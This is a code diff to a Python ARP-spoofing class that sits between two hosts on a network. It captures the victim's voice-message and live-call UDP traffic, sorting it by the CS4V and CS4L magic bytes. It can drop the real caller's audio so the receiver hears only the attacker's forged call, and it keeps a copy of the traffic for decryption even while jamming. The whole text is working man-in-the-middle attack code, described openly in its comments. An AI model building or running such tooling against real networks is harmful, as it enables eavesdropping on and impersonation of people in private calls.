@@ -28,15 +28,14 @@ class ArpSpoofer:
     REPOISON_SECONDS = 1.5
 
     def __init__(self, sender_ip: str, receiver_ip: str, port: int, on_payload,
-                 log=None, iface: str | None = None, is_blocking=None,
-                 call_port: int | None = None, on_call_payload=None, call_is_blocking=None):
+                 log=None, iface: str | None = None, is_blocking=None, call_is_blocking=None):
         self.sender_ip = sender_ip
         self.receiver_ip = receiver_ip
         self.port = int(port)
-        self.on_payload = on_payload          # on_payload(data: bytes, src) per captured MESSAGE datagram
-        self.call_port = int(call_port) if call_port else None
-        self.on_call_payload = on_call_payload  # on_call_payload(data, src) per captured LIVE-CALL datagram
-        self.is_blocking = is_blocking or (lambda: False)         # message jam: drop the victim's voice
+        # on_payload(data, src) per captured voice-channel datagram; the BroadcastListener behind it
+        # reassembles messages (CS4V) and demultiplexes live-call frames (CS4L) to the interceptor.
+        self.on_payload = on_payload
+        self.is_blocking = is_blocking or (lambda: False)            # message jam: drop the victim's voice
         self.call_is_blocking = call_is_blocking or (lambda: False)  # call jam: drop the real live call
         self.log = log or (lambda m, level="info": print(f"[ARP] {m}"))
         self.iface = iface
@@ -142,39 +141,35 @@ class ArpSpoofer:
 
     def _relay_one(self, pkt) -> None:
         from scapy.all import IP, UDP
-        voice = call = None
+        voice = None          # a captured voice-channel payload (message CS4V chunk OR live-call CS4L)
+        is_call = False
         try:
-            if pkt.haslayer(UDP):
-                dports = (pkt[UDP].dport, pkt[UDP].sport)
+            if pkt.haslayer(UDP) and self.port in (pkt[UDP].dport, pkt[UDP].sport):
                 payload = bytes(pkt[UDP].payload)
-                if payload and self.port in dports:
-                    voice = (payload, (pkt[IP].src, pkt[UDP].sport))     # a MESSAGE voice datagram
-                elif payload and self.call_port is not None and self.call_port in dports:
-                    call = (payload, (pkt[IP].src, pkt[UDP].sport))      # a LIVE-CALL datagram
+                if payload:
+                    voice = (payload, (pkt[IP].src, pkt[UDP].sport))
+                    is_call = payload[:4] == b"CS4L"     # live-call frame vs a message chunk (CS4V)
         except Exception:
             pass
         # Jamming = NOT forwarding the victim's audio (we are in the path, so dropping IS the jam -
-        # cleaner than flooding, which the hotspot drops). A message-voice jam drops message voice;
-        # a call jam drops the real sender's live-call frames so the receiver hears only the MITM's
+        # cleaner than flooding, which the hotspot drops). The message jam drops message voice; the
+        # call jam drops the real sender's live-call frames so the receiver hears only the MITM's
         # forgery. Key exchange and every other frame are always relayed, so the link stays up.
-        drop = (voice is not None and self.is_blocking()) or (call is not None and self.call_is_blocking())
-        if not drop:
+        jam = voice is not None and ((is_call and self.call_is_blocking())
+                                     or (not is_call and self.is_blocking()))
+        if not jam:
             try:
                 self._l2.send(pkt)
             except Exception:
                 pass
-        # Always capture for the MITM, even while jamming - it reads what the receiver is denied (and,
-        # for a call, must keep decrypting the real audio to re-voice it).
+        # Always capture for the MITM, even while jamming - it reads what the receiver is denied. The
+        # capture is handed to on_payload (the BroadcastListener), which reassembles messages and
+        # demultiplexes live-call frames to the interceptor by magic.
         if voice is not None:
             try:
                 self._iq.put_nowait(voice)
             except queue.Full:
                 pass                          # drop the intercept copy, never the relay decision
-        if call is not None and self.on_call_payload is not None:
-            try:
-                self.on_call_payload(*call)
-            except Exception:
-                pass
 
     def _intercept_loop(self) -> None:
         while self._running:
